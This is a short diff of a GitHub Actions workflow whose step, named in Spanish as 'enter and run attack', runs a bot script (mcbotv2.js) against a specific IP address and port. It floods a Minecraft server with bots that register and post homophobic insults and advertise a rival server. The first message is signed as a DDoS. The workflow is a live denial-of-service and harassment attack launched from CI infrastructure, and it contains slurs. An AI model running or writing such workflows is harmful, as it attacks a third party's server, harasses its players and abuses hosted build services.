@@ -15,7 +15,7 @@ jobs:
       - name: Entrar y ejecutar ataque
         run: |
           cd ssh2
-          timeout 20 node mcbotv2.js 131.196.198.112 25575 Aa 44444 20 "/register Gays1*923|Gerardo Me la mama y Superman me la pela Estupidos de mierda kakkaka Ddos By not xion" 11
+          timeout 25 node mcbotv2.js 131.196.198.112 25575 rick 44444 25 "/register Gays1*923|Gerardo Baja el ego gay de mierda Best server is ; GalaxyMCPE,sytes,net;19133 Bots by; Ricardo" 1
           
       - name: Limpiar
         if: always()
